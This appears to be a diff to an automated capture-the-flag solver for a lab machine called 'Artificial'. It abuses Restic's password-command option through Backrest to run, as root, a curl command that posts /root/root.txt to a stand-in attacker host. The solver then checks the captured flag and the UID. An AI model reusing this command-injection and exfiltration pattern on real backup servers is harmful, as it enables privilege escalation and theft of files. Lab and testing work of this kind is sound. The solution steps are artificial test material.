@@ -441,8 +441,8 @@ def main():
             print("PASS F5: real Backrest Plan/Backup/Snapshot/Restore/signed-download retrieved config Flag")
 
             command = (
-                "check --password-command 'curl -fsS -X POST "
-                "-H \"X-Uid:$(id -u)\" "
+                "check --password-command 'test \"$(id -u)\" = 0 && "
+                "curl -fsS -X POST -H X-Uid:0 "
                 "--data-binary @/root/root.txt "
                 "http://artificial-attacker:8000/root'"
             )
@@ -456,7 +456,7 @@ def main():
             if CAPTURE["root"] != EXPECTED["root"]:
                 raise RuntimeError("the exact Root Flag was not retrieved through Restic password-command")
             if CAPTURE["root_uid"] != "0":
-                raise RuntimeError("the final command did not prove execution in the root process context")
+                raise RuntimeError("the final command did not prove execution in the root process context; callback UID header was " + repr(CAPTURE["root_uid"]))
             print("PASS F6: real Backrest Run Command and Restic password-command executed as UID 0")
             print("PASS: all six Artificial Flags match the committed release Manifest")
 
